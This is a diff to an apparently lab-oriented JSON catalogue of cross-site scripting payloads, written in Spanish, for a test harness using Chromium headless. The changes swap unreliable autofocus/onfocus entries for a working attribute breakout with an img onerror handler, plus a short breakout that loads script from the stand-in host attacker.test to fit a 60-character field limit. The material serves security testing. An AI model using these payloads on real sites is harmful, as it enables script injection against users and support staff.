@@ -103,10 +103,10 @@
     "familia": "X3",
     "escenario": "ESC-01",
     "contexto_salida": "atributo_value",
-    "carga": "x\"><input autofocus onfocus=\"document.documentElement.setAttribute('data-lab-xss','X3-ESC01-01');console.log('LAB_XSS_MARKER:X3-ESC01-01')\">",
+    "carga": "\"><img src=x onerror=\"document.documentElement.setAttribute('data-lab-xss','X3-ESC01-01');console.log('LAB_XSS_MARKER:X3-ESC01-01')\">",
     "victima": "usuario",
     "resultado_esperado_A": "marcador",
-    "descripcion": "Rompe el atributo value=\"...\" del campo de búsqueda cerrando la comilla y la etiqueta <input>; inyecta un nuevo <input autofocus onfocus=...>. En Chromium, autofocus dispara onfocus sin clic del usuario (a confirmar con el arnés de pilotaje del hito siguiente).",
+    "descripcion": "ESC-01: término de búsqueda reflejado crudo en value=\"...\" (perfil A). Se rompe el atributo e inyecta <img src=x onerror> que dispara sin interacción (no depende de foco, a diferencia de autofocus/onfocus, que no se dispara en Chromium headless).",
     "tipo": "ataque"
   },
   {
@@ -118,18 +118,21 @@
     "victima": "usuario",
     "resultado_esperado_A": "marcador",
     "descripcion": "Rompe solo el atributo value cerrando la comilla, sin cerrar la etiqueta <input>: añade autofocus/onfocus directamente al propio input existente; dummy=\" reabsorbe la comilla final original.",
-    "tipo": "ataque"
+    "tipo": "ataque",
+    "ejecuta_en_A": false,
+    "motivo_no_ejecuta": "Variante de inyección de atributo en el propio <input> (autofocus/onfocus) sin romper la etiqueta. autofocus/onfocus no se dispara sin foco de ventana en Chromium headless, por lo que no ejecuta en el arnés. Se conserva como variante de técnica; ESC-01 por atributo se demuestra con X3-ESC01-01 (breakout + img onerror)."
   },
   {
     "id": "X3-ESC06-01",
     "familia": "X3",
     "escenario": "ESC-06",
     "contexto_salida": "atributo_title",
-    "carga": "x\"><input autofocus onfocus=\"document.documentElement.setAttribute('data-lab-xss','X3-ESC06-01');console.log('LAB_XSS_MARKER:X3-ESC06-01')\">",
+    "carga": "\"><script src=https://attacker.test:8443/m.js></script>",
     "victima": "soporte",
     "resultado_esperado_A": "marcador",
-    "descripcion": "nombre_visible del perfil; rompe title=\"...\" del <span> del listado de soporte (ESC-06) cerrando la etiqueta e inyectando <input autofocus onfocus=...>.",
-    "tipo": "ataque"
+    "descripcion": "ESC-06: nombre_visible se refleja crudo en title=\"...\" del listado de soporte (perfil A, CT-02 off). nombre_visible tiene max_length=60, así que una carga con manejador inline se trunca; se rompe el atributo e inyecta un <script src> externo (m.js) que cabe en 60 y ejecuta sin interacción. El marcador queda con fuente 'm.js'.",
+    "tipo": "ataque",
+    "ejecuta_en_A": true
   },
   {
     "id": "X3-ESC06-02",
@@ -140,7 +143,9 @@
     "victima": "soporte",
     "resultado_esperado_A": "marcador",
     "descripcion": "Alternativa sin depender de foco/interacción: tras romper title=\"...\" del <span>, inyecta <svg onload=...>, que se dispara al insertarse en el DOM. Se incluye por si autofocus/onfocus no se dispara de forma fiable en el arnés sin interacción.",
-    "tipo": "ataque"
+    "tipo": "ataque",
+    "ejecuta_en_A": false,
+    "motivo_no_ejecuta": "La carga inline (setAttribute+console.log tras romper el atributo) mide ~133 caracteres y nombre_visible tiene max_length=60: el servidor la trunca y queda rota, sin ejecutar. ESC-06 solo puede demostrarse por atributo con un payload corto (script externo, X3-ESC06-01). Variante documentada, no ejecutable en A por el límite de 60."
   },
   {
     "id": "X4-ESC03-01",
